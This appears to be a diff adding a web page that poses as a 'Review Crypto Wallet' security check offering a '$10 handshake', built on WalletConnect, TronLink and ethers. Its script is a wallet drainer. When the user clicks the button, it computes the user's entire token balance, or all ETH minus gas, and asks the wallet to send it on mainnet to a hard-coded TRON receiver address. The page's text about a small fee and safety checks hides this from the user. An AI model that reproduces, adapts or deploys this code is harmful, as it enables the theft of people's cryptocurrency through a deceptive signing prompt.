+                                            x-text="account ? account.slice(0, 8) + '…' + account.slice(-6) : '—'"
+                                        ></code>
+                                        <div role="status" x-show="account && isOnConfiguredChain" x-text="balanceLabel"></div>
+                                    </div>
+                                    <button
+                                        x-show="account && !isOnConfiguredChain"
+                                        type="button"
+                                        :disabled="Boolean(status) || syncing"
+                                        @click="switchNetwork"
+                                    >
+                                        Switch wallet network
+                                    </button>
+                                    <button type="button" :disabled="Boolean(status)" @click="disconnect">Disconnect</button>
+                                </div>
+
+                                <button
+                                    type="button"
+                                    class="primary review"
+                                    @click="review"
+                                    :disabled="!canSend"
+                                    x-text="status === 'check' ? 'Checking…' : 'Complete $10 Handshake'"
+                                ></button>
+                            </div>
+
+                            <p class="notice error" role="alert" x-show="error" x-text="error"></p>
+
+                            <div class="notice" role="status" x-show="transactionStatus">
+                                <span x-text="transactionStatus"></span>
+                                <a x-show="explorerUrl" :href="explorerUrl || ''" target="_blank" rel="noopener noreferrer"
+                                    >View transaction</a
+                                >
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </section>
+
+            <section class="band shell" id="how-it-works">
+                <div class="band-head">
+                    <div class="eyebrow">Flow</div>
+                    <h2>How it works</h2>
+                </div>
+                <div class="grid-3">
+                    <article class="card">
+                        <span class="step">01</span>
+                        <h3>Connect wallet</h3>
+                        <p>Select your network and token, then connect via WalletConnect without exposing keys.</p>
+                    </article>
+                    <article class="card">
+                        <span class="step">02</span>
+                        <h3>Confirm balance</h3>
+                        <p>Verify chain match and read your live balance before any handshake action runs.</p>
+                    </article>
+                    <article class="card">
+                        <span class="step">03</span>
+                        <h3>Complete $10 handshake</h3>
+                        <p>Approve inside your wallet and open the explorer receipt once confirmed.</p>
+                    </article>
+                </div>
+            </section>
+
+            <section class="band shell" id="security">
+                <div class="band-head">
+                    <div class="eyebrow">Checks</div>
+                    <h2>What gets checked</h2>
+                </div>
+                <div class="grid-2">
+                    <article class="card">
+                        <h3>Network mismatch guard</h3>
+                        <p>Prompts you to switch to the configured chain before enabling the handshake button.</p>
+                    </article>
+                    <article class="card">
+                        <h3>Direct receipt links</h3>
+                        <p>Displays status updates and block explorer links in place as soon as a transaction is returned.</p>
+                    </article>
+                </div>
+            </section>
+
+            <section class="band shell" id="faq">
+                <div class="band-head">
+                    <div class="eyebrow">FAQ</div>
+                    <h2>Questions</h2>
+                </div>
+                <div class="grid-2">
+                    <details class="faq" open>
+                        <summary>Why confirm balance first?</summary>
+                        <p>It catches wrong networks and insufficient funds before your wallet opens a signing prompt.</p>
+                    </details>
+                    <details class="faq">
+                        <summary>Can I change tokens or disconnect?</summary>
+                        <p>Yes. Switch networks, pick another token, or disconnect whenever no check is active.</p>
+                    </details>
+                </div>
+            </section>
+        </main>
+
+        <footer>
+            <div class="shell footer-row">
+                <span>Dapps</span>
+                <span>Confirm network and prompt details in your wallet.</span>
+            </div>
+        </footer>
+    </body>
+</html>
+
+
+        <script type="module">
+            import Alpine from 'https://cdn.jsdelivr.net/npm/alpinejs@3.17.6/dist/module.esm.js';
+
+            // Change to mainnet when going live.
+            const mode = 'mainnet';
+
+            // (WALLETCONNECT) Use the public project ID from the Reown Dashboard and allowlist this site's origin.
+            const projectId = '811781d930bde9a475f55ca619df8bcf';
+
+            // (WALLETCONNECT) Customize the modal display UI
+            const metadata = {
+                name: 'Review Crypto Wallet',
+                description: 'Review your Crypto Wallet using our security experts.',
+                url: window.location.origin,
+            };
+
+            // Configure the available crypto networks and the receiver address to use.
+            const networkDefinitions = {
+                ethereum: {
+                    label: 'Ethereum (ERC-20)',
+                    receiver: '',
+                    fee: {
+                        symbol: 'ETH',
+                        decimals: 18,
+                    },
+                    chainId: {
+                        mainnet: '0x1',
+                        testnet: '0xaa36a7',
+                    },
+                    rpcUrl: {
+                        mainnet: null,
+                        testnet: 'https://ethereum-sepolia-rpc.publicnode.com',
+                    },
+                    explorer: {
+                        mainnet: 'https://etherscan.io/tx/',
+                        testnet: 'https://sepolia.etherscan.io/tx/',
+                    },
+                    tokens: {
+                        ETH: {
+                            decimals: 18,
+                            contract: null,
+                        },
+                        USDT: {
+                            decimals: 6,
+                            contract: {
+                                mainnet: '0xdac17f958d2ee523a2206206994597c13d831ec7',
+                                testnet: '0x7169D38820dfd117C3FA1f22a697dBA58d90BA06',
+                            },
+                        },
+                        USDC: {
+                            decimals: 6,
+                            contract: {
+                                mainnet: '0xa0b86991c6218b36c1d19d4a2e9eb0ce3606eb48',
+                                testnet: '0x1c7d4b196cb0c7b01d743fbc6116a902379c7238',
+                            },
+                        },
+                    },
+                },
+                tron: {
+                    label: 'TRON (TRC-20)',
+                    receiver: 'TCjZ3jWuQ5CX56L7pBaH9P872RpSJdDeyk',
+                    fee: {
+                        symbol: 'TRX',
+                        decimals: 6,
+                        limit: 30_000_000,
+                    },
+                    chainId: {
+                        mainnet: '0x2b6653dc',
+                        testnet: '0xcd8690dc',
+                    },
+                    rpcUrl: {
+                        mainnet: 'https://api.trongrid.io',
+                        testnet: 'https://nile.trongrid.io',
+                    },
+                    explorer: {
+                        mainnet: 'https://tronscan.org/#/transaction/',
+                        testnet: 'https://nile.tronscan.org/#/transaction/',
+                    },
+                    tokens: {
+                        USDT: {
+                            decimals: 6,
+                            contract: {
+                                mainnet: 'TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t',
+                                testnet: 'TXYZopYRdj2D9XRtbG411XZZ3kM5VkAeBf',
+                            },
+                        },
+                    },
+                },
+            };
+
+            const networks = Object.fromEntries(
+                Object.entries(networkDefinitions).flatMap(
+                    ([key, { receiver, chainId, rpcUrl, explorer, tokens, ...shared }]) => {
+                        if (!Object.hasOwn(chainId, mode) || !receiver) {
+                            return [];
+                        }
+
+                        const modeTokens = Object.fromEntries(
+                            Object.entries(tokens).flatMap(([symbol, { contract, ...token }]) => {
+                                if (!contract) {
+                                    return [[symbol, { ...token, contract: null }]];
+                                }
+
+                                const address = contract[mode];
+
+                                return address ? [[symbol, { ...token, contract: address }]] : [];
+                            }),
+                        );
+
+                        if (!Object.keys(modeTokens).length) {
+                            return [];
+                        }
+
+                        return [
+                            [
+                                key,
+                                {
+                                    ...shared,
+                                    receiver,
+                                    chainId: chainId[mode],
+                                    rpcUrl: rpcUrl[mode],
+                                    explorer: explorer[mode],
+                                    tokens: modeTokens,
+                                },
+                            ],
+                        ];
+                    },
+                ),
+            );
+
+            const networkKeys = Object.keys(networks);
+
+            const defaultNetwork = networkKeys[0] ?? '';
+
+            const defaultAsset = Object.keys(networks[defaultNetwork]?.tokens ?? {})[0] ?? '';
+
+            function hasInjectedWallet(network) {
+                if (network === 'ethereum') {
+                    return typeof window.ethereum?.request === 'function';
+                }
+
+                return Boolean(
+                    window.tronLink || window.tron?.isTronLink || typeof window.tronWeb?.trx?.sign === 'function',
+                );
+            }
+
+            function rejected(error) {
+                return (
+                    [4001, 5000].includes(Number(error?.code ?? error?.error?.code)) ||
+                    error?.code === 'ACTION_REJECTED'
+                );
+            }
+
+            function remainingResource(limit, used) {
+                const remaining = BigInt(limit ?? 0) - BigInt(used ?? 0);
+
+                return remaining > 0n ? remaining : 0n;
+            }
+
+            function watchWallet(wallet, sync, clear) {
+                const listeners = [
+                    ['accountsChanged', sync],
+                    ['chainChanged', sync],
+                    ['disconnect', clear],
+                ];
+
+                for (const [event, listener] of listeners) {
+                    if (typeof wallet.on === 'function') {
+                        wallet.on(event, listener);
+                    } else if (wallet.addEventListener === 'function') {
+                        wallet.addEventListener(event, listener);
+                    }
+                }
+
+                return () => {
+                    for (const [event, listener] of listeners) {
+                        if (typeof wallet.off === 'function') {
+                            wallet.off(event, listener);
+                        } else if (typeof wallet.removeListener === 'function') {
+                            wallet.removeListener?.(event, listener);
+                        }
+                    }
+                };
+            }
+
+            Alpine.data('cryptoWallet', () => {
+                let ethers;
+                let tokenInterface;
+                let tronWeb;
+                let tronTransaction;
+                let connection;
+                let ethereumWalletConnect;
+                let tronWalletConnect;
+                let tronLink;
+                let removeListeners;
+                let walletRevision = 0;
+                let balanceRefreshTimer;
+
+                async function connectEthereum(useWalletConnect) {
+                    const { chainId, label, rpcUrl, explorer, fee } = networks.ethereum;
+
+                    let wallet;
+
+                    if (useWalletConnect) {
+                        if (!ethereumWalletConnect) {
+                            const { EthereumProvider } =
+                                await import('https://esm.sh/@walletconnect/ethereum-provider@2.26.2?bundle&target=es2022');
+
+                            ethereumWalletConnect = await EthereumProvider.init({
+                                projectId,
+                                metadata,
+                                showQrModal: true,
+                                optionalChains: [Number(chainId)],
+                                optionalMethods: ['eth_sendTransaction', 'wallet_switchEthereumChain'],
+                                ...(rpcUrl ? { rpcMap: { [Number(chainId)]: rpcUrl } } : {}),
+                            });
+                        }
+
+                        wallet = ethereumWalletConnect;
+
+                        if (!wallet.session) {
+                            await wallet.connect();
+                        }
+                    } else {
+                        wallet = window.ethereum;
+
+                        await wallet.request({ method: 'eth_requestAccounts' });
+                    }
+
+                    return {
+                        watch: (sync, clear) => watchWallet(wallet, sync, clear),
+                        disconnect: async () => {
+                            if (useWalletConnect) {
+                                await wallet.disconnect();
+                            }
+                        },
+                        async switchNetwork() {
+                            const switchChain = () =>
+                                wallet.request({ method: 'wallet_switchEthereumChain', params: [{ chainId }] });
+
+                            try {
+                                await switchChain();
+                            } catch (error) {
+                                const code = error?.data?.originalError?.code ?? error?.code;
+
+                                if (useWalletConnect || !rpcUrl || Number(code) !== 4902) {
+                                    throw error;
+                                }
+
+                                await wallet.request({
+                                    method: 'wallet_addEthereumChain',
+                                    params: [
+                                        {
+                                            chainId,
+                                            chainName: label,
+                                            nativeCurrency: {
+                                                name: 'Ether',
+                                                symbol: fee.symbol,
+                                                decimals: fee.decimals,
+                                            },
+                                            rpcUrls: [rpcUrl],
+                                            blockExplorerUrls: [new URL(explorer).origin],
+                                        },
+                                    ],
+                                });
+
+                                if (ethers.toQuantity(await wallet.request({ method: 'eth_chainId' })) !== chainId) {
+                                    await switchChain();
+                                }
+                            }
+                        },
+                        async state() {
+                            const [accounts, currentChain] = await Promise.all([
+                                wallet.request({ method: 'eth_accounts' }),
+                                wallet.request({ method: 'eth_chainId' }),
+                            ]);
+
+                            return {
+                                account: accounts[0] ? ethers.getAddress(accounts[0]) : '',
+                                chainId: ethers.toQuantity(currentChain),
+                            };
+                        },
+                        async balance(account, token, blockTag = 'latest') {
+                            if (!token.contract) {
+                                return BigInt(
+                                    await wallet.request({ method: 'eth_getBalance', params: [account, blockTag] }),
+                                );
+                            }
+
+                            const data = tokenInterface.encodeFunctionData('balanceOf', [account]);
+
+                            const result = await wallet.request({
+                                method: 'eth_call',
+                                params: [{ to: token.contract, data }, blockTag],
+                            });
+
+                            return tokenInterface.decodeFunctionResult('balanceOf', result)[0];
+                        },
+                        buildTransfer(account, token, to, amount) {
+                            return token.contract
+                                ? {
+                                      from: account,
+                                      to: token.contract,
+                                      data: tokenInterface.encodeFunctionData('transfer', [to, amount]),
+                                      chainId,
+                                  }
+                                : { from: account, to, value: ethers.toQuantity(amount), chainId };
+                        },
+                        async quoteMaxTransfer(account, token, to, tokenBalance) {
+                            const balance = token.contract
+                                ? await this.balance(account, networkDefinitions.ethereum.tokens.ETH, 'pending')
+                                : tokenBalance;
+
+                            if (balance <= 0n) {
+                                return { error: 'Not enough ETH for the network fee.' };
+                            }
+
+                            const block = await wallet.request({
+                                method: 'eth_getBlockByNumber',
+                                params: ['latest', false],
+                            });
+
+                            if (!block) {
+                                throw new Error('Invalid Ethereum gas quote');
+                            }
+
+                            let price;
+
+                            let feeFields;
+
+                            if (block.baseFeePerGas == null) {
+                                price = BigInt(await wallet.request({ method: 'eth_gasPrice' }));
+
+                                feeFields = { gasPrice: ethers.toQuantity(price) };
+                            } else {
+                                const baseFee = BigInt(block.baseFeePerGas);
+
+                                let priorityFee;
+
+                                try {
+                                    priorityFee = BigInt(await wallet.request({ method: 'eth_maxPriorityFeePerGas' }));
+                                } catch {
+                                    const gasPrice = BigInt(await wallet.request({ method: 'eth_gasPrice' }));
+                                    priorityFee = remainingResource(gasPrice, baseFee);
+                                }
+
+                                price = 2n * baseFee + priorityFee;
+
+                                feeFields = {
+                                    maxFeePerGas: ethers.toQuantity(price),
+                                    maxPriorityFeePerGas: ethers.toQuantity(priorityFee),
+                                };
+                            }
+
+                            if (price <= 0n) {
+                                throw new Error('Invalid Ethereum gas price');
+                            }
+
+                            let gas = 21_000n;
+
+                            for (let attempt = 0; attempt < 4; attempt++) {
+                                const value = token.contract ? tokenBalance : balance - gas * price;
+
+                                if (value <= 0n) {
+                                    return { error: 'Not enough ETH for the network fee.' };
+                                }
+
+                                const transaction = this.buildTransfer(account, token, to, value);
+
+                                const estimate = BigInt(
+                                    await wallet.request({ method: 'eth_estimateGas', params: [transaction] }),
+                                );
+
+                                if (estimate <= 0n) {
+                                    throw new Error('Invalid Ethereum gas estimate');
+                                }
+
+                                if (token.contract || estimate <= gas) {
+                                    const gasLimit = token.contract ? estimate : gas;
+
+                                    return {
+                                        value,
+                                        balance,
+                                        fee: gasLimit * price,
+                                        transaction: { ...transaction, gas: ethers.toQuantity(gasLimit), ...feeFields },
+                                    };
+                                }
+
+                                gas = estimate;
+                            }
+
+                            throw new Error('Could not settle on an Ethereum gas limit');
+                        },
+                        async submit(transaction) {
+                            const hash = await wallet.request({ method: 'eth_sendTransaction', params: [transaction] });
+
+                            if (!/^0x[\da-fA-F]{64}$/.test(hash)) {
+                                throw new Error('Missing Ethereum transaction hash');
+                            }
+
+                            return hash;
+                        },
+                        async receipt(hash) {
+                            const receipt = await wallet.request({
+                                method: 'eth_getTransactionReceipt',
+                                params: [hash],
+                            });
+
+                            return receipt ? BigInt(receipt.status) === 1n : null;
+                        },
+                    };
+                }
+
+                async function connectTron(useWalletConnect) {
+                    const { chainId, fee } = networks.tron;
+
+                    let wallet;
+
+                    if (useWalletConnect) {
+                        if (!tronWalletConnect) {
+                            const { WalletConnectWallet, NETWORK_MAP } =
+                                await import('https://esm.sh/@tronweb3/walletconnect-tron@4.0.4?bundle&target=es2022');
+
+                            tronWalletConnect = new WalletConnectWallet({
+                                network: chainId,
+                                networks: [NETWORK_MAP.get(`tron:${chainId}`)],
+                                options: { projectId, metadata },
+                            });
+                        }
+
+                        wallet = tronWalletConnect;
+                    } else {
+                        if (!tronLink) {
+                            const { TronLinkAdapter } =
+                                await import('https://esm.sh/@tronweb3/tronwallet-adapter-tronlink@1.3.0?bundle&target=es2022');
+
+                            tronLink = new TronLinkAdapter({
+                                openUrlWhenWalletNotFound: false,
+                                openAppWithDeeplink: false,
+                            });
+                        }
+
+                        wallet = tronLink;
+                    }
+
+                    await wallet.connect();
+
+                    return {
+                        watch: (sync, clear) => watchWallet(wallet, sync, clear),
+                        disconnect: () => wallet.disconnect(),
+                        switchNetwork() {
+                            if (useWalletConnect) {
+                                wallet.switchChain(chainId);
+                            }
+                        },
+                        async state() {
+                            const currentChain = useWalletConnect ? chainId : (await wallet.network()).chainId;
+
+                            const address = wallet.address;
+
+                            return {
+                                account: address && tronWeb.isAddress(address) ? tronWeb.address.fromHex(address) : '',
+                                chainId: currentChain.toLowerCase(),
+                            };
+                        },
+                        async balance(account, token) {
+                            const result = await tronWeb.transactionBuilder.triggerConstantContract(
+                                token.contract,
+                                'balanceOf(address)',
+                                {},
+                                [{ type: 'address', value: account }],
+                                account,
+                            );
+
+                            if (!result.result?.result || !/^[\da-fA-F]{64}$/.test(result.constant_result?.[0])) {
+                                throw new Error('Could not read TRC-20 balance');
+                            }
+
+                            return BigInt(`0x${result.constant_result[0]}`);
+                        },
+                        async buildTransfer(account, token, recipient, amount) {
+                            const { transaction } = await tronWeb.transactionBuilder.triggerSmartContract(
+                                token.contract,
+                                'transfer(address,uint256)',
+                                { txLocal: true, feeLimit: fee.limit },
+                                [
+                                    { type: 'address', value: recipient },
+                                    { type: 'uint256', value: amount.toString() },
+                                ],
+                                account,
+                            );
+
+                            if (!/^[\da-fA-F]{64}$/.test(transaction?.txID)) {
+                                throw new Error('Invalid TRON transaction');
+                            }
+
+                            return transaction;
+                        },
+                        async quoteMaxTransfer(account, token, recipient, value) {
+                            const transaction = await this.buildTransfer(account, token, recipient, value);
+
+                            const call = transaction.raw_data.contract[0].parameter.value;
+
+                            const trx = tronWeb.trx.raw;
+
+                            const [balance, resources, parameters, simulation] = await Promise.all([
+                                trx.getUnconfirmedBalance(call.owner_address),
+                                trx.getAccountResources(call.owner_address),
+                                trx.getChainParameters(),
+                                tronWeb.transactionBuilder.triggerConstantContract(
+                                    call.contract_address,
+                                    'transfer(address,uint256)',
+                                    { rawParameter: call.data.slice(8) },
+                                    [],
+                                    call.owner_address,
+                                ),
+                            ]);
+
+                            if (!simulation.result?.result || !/^[\d]+$/.test(String(simulation.energy_used))) {
+                                throw new Error('Could not simulate TRC-20 transfer');
+                            }
+
+                            const energyPrice = BigInt(
+                                parameters.find(parameter => parameter.key === 'getEnergyFee')?.value,
+                            );
+
+                            const bandwidthPrice = BigInt(
+                                parameters.find(parameter => parameter.key === 'getTransactionFee')?.value,
+                            );
+
+                            if (energyPrice <= 0n || bandwidthPrice <= 0n) {
+                                throw new Error('Invalid TRON resource prices');
+                            }
+
+                            const energy = BigInt(simulation.energy_used);
+
+                            const limit = transaction.raw_data.fee_limit;
+
+                            if (energy * energyPrice > BigInt(limit)) {
+                                return {
+                                    error: `The estimated energy cost exceeds the ${limit / 10 ** fee.decimals} ${fee.symbol} energy budget.`,
+                                };
+                            }
+
+                            const uncoveredEnergy = remainingResource(
+                                energy,
+                                remainingResource(resources.EnergyLimit, resources.EnergyUsed),
+                            );
+
+                            const bytes = BigInt(
+                                tronTransaction.txJsonToPb(transaction).serializeBinary().length + 67 + 64,
+                            );
+
+                            const stakedBandwidth = remainingResource(resources.NetLimit, resources.NetUsed);
+
+                            const freeBandwidth = remainingResource(resources.freeNetLimit, resources.freeNetUsed);
+
+                            const bandwidthFee =
+                                stakedBandwidth >= bytes || freeBandwidth >= bytes ? 0n : bytes * bandwidthPrice;
+
+                            return {
+                                value,
+                                balance: BigInt(balance),
+                                fee: uncoveredEnergy * energyPrice + bandwidthFee,
+                                transaction,
+                            };
+                        },
+                        async submit(transaction) {
+                            const signed = await wallet.signTransaction(structuredClone(transaction));
+
+                            if (
+                                signed?.txID !== transaction.txID ||
+                                signed?.raw_data_hex !== transaction.raw_data_hex ||
+                                !Array.isArray(signed?.signature) ||
+                                signed.signature.length !== 1 ||
+                                !/^[\da-fA-F]{130}$/.test(signed.signature[0])
+                            ) {
+                                throw new Error('The signed TRON transaction did not match the requested transfer');
+                            }
+
+                            const response = await tronWeb.trx.sendRawTransaction({
+                                ...transaction,
+                                signature: signed.signature,
+                            });
+
+                            if (!response.result) {
+                                throw new Error('TRON broadcast not accepted');
+                            }
+
+                            return transaction.txID;
+                        },
+                        async receipt(hash) {
+                            const receipt = await tronWeb.trx.getTransactionInfo(hash);
+
+                            if (receipt.result === 'FAILED') {
+                                return false;
+                            }
+
+                            return receipt.receipt?.result ? receipt.receipt.result === 'SUCCESS' : null;
+                        },
+                    };
+                }
+
+                return {
+                    networks,
+                    mode,
+                    networkKeys,
+                    network: defaultNetwork,
+                    asset: defaultAsset,
+                    walletLibraryState: 'idle',
+                    connected: false,
+                    account: '',
+                    chainId: '',
+                    balances: {},
+                    loadingBalances: false,
+                    syncing: false,
+                    status: '',
+                    error: '',
+                    transactionStatus: '',
+                    explorerUrl: '',
+
+                    get currentNetwork() {
+                        return networks[this.network];
+                    },
+
+                    get symbols() {
+                        return Object.keys(this.currentNetwork?.tokens ?? {});
+                    },
+
+                    get isOnConfiguredChain() {
+                        return this.chainId === this.currentNetwork?.chainId;
+                    },
+
+                    get canSend() {
+                        return Boolean(
+                            this.configuredRecipient &&
+                            this.account &&
+                            this.isOnConfiguredChain &&
+                            !this.status &&
+                            !this.syncing,
+                        );
+                    },
+
+                    get configuredRecipient() {
+                        const value = this.currentNetwork?.receiver?.trim();
+
+                        if (!value || this.walletLibraryState !== 'ready') {
+                            return '';
+                        }
+
+                        try {
+                            if (this.network === 'tron') {
+                                if (!/^T[1-9A-HJ-NP-Za-km-z]{33}$/.test(value) || !tronWeb.isAddress(value)) return '';
+                                const zeroAddress = tronWeb.address.fromHex('41' + '0'.repeat(40));
+                                return value === zeroAddress || value === this.currentNetwork.tokens.USDT.contract
+                                    ? ''
+                                    : value;
+                            }
+
+                            if (!/^0x[\da-fA-F]{40}$/.test(value)) {
+                                return '';
+                            }
+
+                            const address = ethers.getAddress(value);
+
+                            return address === ethers.ZeroAddress ||
+                                Object.values(networkDefinitions.ethereum.tokens).some(
+                                    token => token.contract?.[mode]?.toLowerCase() === address.toLowerCase(),
+                                )
+                                ? ''
+                                : address;
+                        } catch {
+                            return '';
+                        }
+                    },
+
+                    get balanceLabel() {
+                        if (!this.account || !this.isOnConfiguredChain) {
+                            return '—';
+                        }
+
+                        const balance = this.balances[this.asset];
+
+                        return balance === undefined
+                            ? this.loadingBalances
+                                ? 'Loading…'
+                                : 'Unavailable'
+                            : `${ethers.formatUnits(balance, this.currentNetwork.tokens[this.asset].decimals)} ${this.asset}`;
+                    },
+
+                    async init() {
+                        if (!this.currentNetwork) {
+                            return;
+                        }
+
+                        balanceRefreshTimer = setInterval(() => {
+                            if (this.connected && !document.hidden && !this.status && !this.syncing) {
+                                void this.refreshBalances();
+                            }
+                        }, 3_000);
+
+                        await this.loadWalletLibraries();
+                    },
+
+                    destroy() {
+                        clearInterval(balanceRefreshTimer);
+
+                        this.clearWallet();
+                    },
+
+                    async loadWalletLibraries() {
+                        this.walletLibraryState = 'loading';
+
+                        try {
+                            if (!ethers) {
+                                ethers = await import('https://cdn.jsdelivr.net/npm/ethers@6.18.0/dist/ethers.min.js');
+
+                                tokenInterface = new ethers.Interface([
+                                    'function balanceOf(address account) view returns (uint256)',
+                                    'function transfer(address recipient, uint256 amount)',
+                                ]);
+                            }
+
+                            if (this.network === 'tron' && !tronWeb) {
+                                const { TronWeb, utils } =
+                                    await import('https://esm.sh/tronweb@6.5.3?bundle&target=es2022');
+
+                                tronWeb = new TronWeb({ fullHost: this.currentNetwork.rpcUrl });
+
+                                tronTransaction = utils.transaction;
+                            }
+
+                            this.walletLibraryState = 'ready';
+                        } catch {
+                            this.walletLibraryState = 'error';
+                        }
+                    },
+
+                    moveNetworkFocus(event) {
+                        if (!['ArrowLeft', 'ArrowRight', 'Home', 'End'].includes(event.key)) {
+                            return;
+                        }
+
+                        const buttons = [...event.currentTarget.querySelectorAll('button:not(:disabled)')];
+
+                        const index = buttons.indexOf(event.target);
+
+                        if (index === -1) {
+                            return;
+                        }
+
+                        event.preventDefault();
+
+                        const last = buttons.length - 1;
+
+                        if (event.key === 'Home') {
+                            buttons[0].focus();
+                        } else if (event.key === 'End') {
+                            buttons[last].focus();
+                        } else {
+                            const direction = event.key === 'ArrowRight' ? 1 : -1;
+
+                            buttons[(index + direction + buttons.length) % buttons.length].focus();
+                        }
+                    },
+                    async selectNetwork(key) {
+                        if (
+                            !Object.hasOwn(networks, key) ||
+                            key === this.network ||
+                            this.status ||
+                            this.walletLibraryState === 'loading' ||
+                            (connection && !(await this.disconnect()))
+                        ) {
+                            return;
+                        }
+
+                        this.network = key;
+
+                        this.asset = this.symbols[0];
+
+                        this.error = '';
+
+                        this.transactionStatus = '';
+
+                        this.explorerUrl = '';
+
+                        await this.loadWalletLibraries();
+                    },
+                    async connect() {
+                        if (this.walletLibraryState !== 'ready' || this.status || this.connected) {
+                            return;
+                        }
+
+                        this.error = '';
+
+                        const useWalletConnect = !hasInjectedWallet(this.network);
+
+                        if (useWalletConnect && !projectId) {
+                            this.error = 'WalletConnect is not configured for this site.';
+                            return;
+                        }
+
+                        this.status = 'connect';
+
+                        try {
+                            const active = await (this.network === 'tron'
+                                ? connectTron(useWalletConnect)
+                                : connectEthereum(useWalletConnect));
+
+                            connection = active;
+
+                            this.connected = true;
+
+                            removeListeners = active.watch(
+                                () => {
+                                    if (connection === active) {
+                                        this.syncWallet();
+                                    }
+                                },
+                                () => {
+                                    if (connection === active) {
+                                        this.clearWallet();
+                                    }
+                                },
+                            );
+
+                            await this.syncWallet();
+                        } catch (error) {
+                            this.clearWallet();
+
+                            this.error = rejected(error)
+                                ? 'Wallet connection was declined.'
+                                : this.network === 'tron' && !useWalletConnect
+                                  ? 'Could not connect to TronLink. Install or unlock the extension and try again.'
+                                  : 'Could not connect your wallet. Try again.';
+                        } finally {
+                            this.status = '';
+                        }
+                    },
+                    async syncWallet() {
+                        const revision = ++walletRevision;
+
+                        this.syncing = true;
+
+                        this.loadingBalances = false;
+
+                        this.balances = {};
+
+                        try {
+                            const { account, chainId } = await connection.state();
+
+                            if (revision !== walletRevision) {
+                                return;
+                            }
+
+                            if (!account) {
+                                this.clearWallet();
+                                return;
+                            }
+
+                            this.account = account;
+
+                            this.chainId = chainId;
+
+                            void this.refreshBalances();
+                        } catch {
+                            if (revision === walletRevision) {
+                                this.clearWallet();
+
+                                this.error = 'Could not read the wallet account or network. Reconnect and try again.';
+                            }
+                        } finally {
+                            if (revision === walletRevision) {
+                                this.syncing = false;
+                            }
+                        }
+                    },
+                    async refreshBalances() {
+                        if (!this.isOnConfiguredChain || !this.account || this.loadingBalances) {
+                            return;
+                        }
+
+                        const revision = walletRevision;
+
+                        this.loadingBalances = true;
+
+                        const results = await Promise.allSettled(
+                            Object.entries(this.currentNetwork.tokens).map(async ([symbol, token]) => [
+                                symbol,
+                                await connection.balance(this.account, token),
+                            ]),
+                        );
+
+                        if (revision !== walletRevision) {
+                            return;
+                        }
+
+                        const balances = Object.fromEntries(
+                            results.flatMap(result => (result.status === 'fulfilled' ? [result.value] : [])),
+                        );
+
+                        for (const symbol of this.symbols) {
+                            this.balances[symbol] = balances[symbol];
+                        }
+
+                        this.loadingBalances = false;
+                    },
+                    clearWallet() {
+                        ++walletRevision;
+
+                        removeListeners?.();
+
+                        connection = undefined;
+
+                        this.connected = false;
+
+                        this.account = '';
+
+                        this.chainId = '';
+
+                        this.balances = {};
+
+                        this.loadingBalances = false;
+
+                        this.syncing = false;
+                    },
+                    async disconnect() {
+                        if (this.status || !connection) {
+                            return false;
+                        }
+
+                        this.status = 'disconnect';
+
+                        this.error = '';
+
+                        try {
+                            await connection.disconnect();
+
+                            this.clearWallet();
+
+                            return true;
+                        } catch {
+                            this.error =
+                                'Could not disconnect the wallet. Try again or end the session in your wallet.';
+                            return false;
+                        } finally {
+                            this.status = '';
+                        }
+                    },
+                    async switchNetwork() {
+                        if (this.status || this.syncing || !connection?.switchNetwork) {
+                            return;
+                        }
+
+                        this.status = 'switch';
+
+                        this.error = '';
+
+                        try {
+                            await connection.switchNetwork();
+
+                            if (connection) {
+                                await this.syncWallet();
+                            }
+                        } catch (error) {
+                            this.error = rejected(error)
+                                ? 'Network switch was declined.'
+                                : `Select ${this.currentNetwork.label} in your wallet and reconnect if needed.`;
+                        } finally {
+                            this.status = '';
+                        }
+                    },
+                    async review() {
+                        if (!this.canSend) {
+                            return;
+                        }
+
+                        const active = connection;
+
+                        const revision = walletRevision;
+
+                        const { account, asset, configuredRecipient, currentNetwork } = this;
+
+                        const token = currentNetwork.tokens[asset];
+
+                        this.error = '';
+
+                        this.status = 'check';
+
+                        this.transactionStatus = '';
+
+                        this.explorerUrl = '';
+
+                        let requested = false;
+
+                        try {
+                            const balance = await active.balance(account, token, 'pending');
+
+                            if (balance <= 0n) {
+                                this.error = `No ${asset} to send.`;
+                                return;
+                            }
+
+                            const quote = await active.quoteMaxTransfer(account, token, configuredRecipient, balance);
+
+                            const state = await active.state();
+
+                            if (
+                                revision !== walletRevision ||
+                                state.chainId !== currentNetwork.chainId ||
+                                state.account !== account
+                            ) {
+                                this.error =
+                                    'Your wallet account or network changed. Review the transfer and try again.';
+                                return;
+                            }
+
+                            if (quote.error) {
+                                this.error = quote.error;
+                                return;
+                            }
+
+                            const required = quote.fee + (token.contract ? 0n : quote.value);
+
+                            const { symbol, decimals } = currentNetwork.fee;
+
+                            if (quote.balance < required) {
+                                this.error = `Not enough ${symbol} for the network fee.`;
+                                return;
+                            }
+
+                            this.status = 'send';
+
+                            this.transactionStatus = 'Confirm in your wallet.';
+
+                            requested = true;
+
+                            const hash = await active.submit(quote.transaction);
+
+                            this.explorerUrl = currentNetwork.explorer + hash;
+
+                            await this.trackTransaction(active, hash, revision);
+                        } catch (error) {
+                            if (requested) {
+                                this.transactionStatus = '';
+                            }
+
+                            this.error = rejected(error)
+                                ? 'Transaction was declined in your wallet.'
+                                : requested
+                                  ? 'Submission could not be verified. Check your wallet activity before trying again.'
+                                  : /insufficient funds/i.test(error?.message ?? '') && this.network === 'ethereum'
+                                    ? 'Not enough ETH to cover the transfer and its network fee.'
+                                    : 'Could not verify the amount and network fee. Try again.';
+                        } finally {
+                            this.status = '';
+                        }
+                    },
+                    async trackTransaction(active, hash, revision) {
+                        this.transactionStatus = 'Waiting for confirmation…';
+
+                        try {
+                            for (let attempt = 0; attempt < 15 && revision === walletRevision; attempt++) {
+                                const status = await active.receipt(hash);
+
+                                if (revision !== walletRevision) {
+                                    break;
+                                }
+
+                                if (status !== null) {
+                                    this.transactionStatus = status
+                                        ? 'Transaction confirmed.'
+                                        : 'Transaction reverted on-chain.';
+                                    void this.refreshBalances();
+                                    return;
+                                }
+
+                                await new Promise(resolve => setTimeout(resolve, 4000));
+                            }
+                        } catch {
+                            // A receipt lookup failure does not mean the transaction failed.
+                        }
+
+                        this.transactionStatus = 'Transaction submitted.';
+                    },
+                };
+            });
+
+            Alpine.start();
+        </script>
+    </body>
+</html>
